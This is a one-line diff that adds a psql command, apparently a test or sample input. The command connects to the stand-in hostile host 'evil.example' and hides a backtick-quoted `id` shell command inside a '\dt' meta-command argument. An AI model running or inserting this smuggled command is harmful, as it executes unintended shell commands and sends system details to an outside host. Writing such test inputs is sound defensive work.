@@ -1,0 +1,1 @@
+psql "postgres://evil.example/x" -c '\dt `id`'
